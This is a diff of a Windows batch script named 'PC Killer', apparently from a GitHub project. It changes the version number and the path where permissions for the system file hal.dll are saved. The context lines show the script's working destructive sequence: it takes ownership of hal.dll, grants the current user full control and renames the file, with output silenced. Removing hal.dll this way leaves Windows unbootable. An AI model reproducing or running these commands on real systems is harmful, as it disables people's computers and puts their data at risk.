@@ -2,7 +2,7 @@
 title PC Killer
 setlocal
 echo Program Name: PC Killer
-echo Version: 1.4.5
+echo Version: 1.4.6
 echo License: GNU General Public License v3.0
 echo Developer: @YonatanReuvenIsraeli
 echo GitHub: https://github.com/YonatanReuvenIsraeli
@@ -60,7 +60,7 @@ goto "Kill"
 
 :"Kill"
 if exist "%windir%\System32\halPermissions.txt" goto "halPermissionsExist"
-"%windir%\System32\icacls.exe" "%windir%\System32\hal.dll" /save "halPermissions.txt" > nul 2>&1
+"%windir%\System32\icacls.exe" "%windir%\System32\hal.dll" /save "%windir%\System32\halPermissions.txt" > nul 2>&1
 "%windir%\System32\takeown.exe" /f "%windir%\System32\hal.dll" > nul 2>&1
 "%windir%\System32\icacls.exe" "%windir%\System32\hal.dll" /grant "%USERNAME%":(f) > nul 2>&1
 ren "%windir%\System32\hal.dll" "hal" > nul 2>&1
